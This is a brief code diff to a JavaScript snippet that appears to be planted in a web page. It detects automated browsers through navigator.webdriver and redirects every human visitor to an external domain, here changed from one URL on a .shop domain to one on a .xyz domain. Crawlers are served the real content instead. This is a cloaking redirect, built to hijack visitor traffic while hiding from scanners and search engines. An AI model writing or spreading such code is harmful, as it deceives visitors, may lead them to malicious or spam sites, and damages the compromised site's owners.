@@ -14,7 +14,7 @@ var isLikelyBot =
   navigator.webdriver === true;     
 
 if (!isLikelyBot) {
-  window.location.replace("https://f6qb.shop/3/rd.php?url=/l/fSgA");
+  window.location.replace("https://smotrim-filmix.xyz/Dela-2026-H7nd/7642");
 } else {
   console.log("Bot/crawler-like detected → serving content");
 }
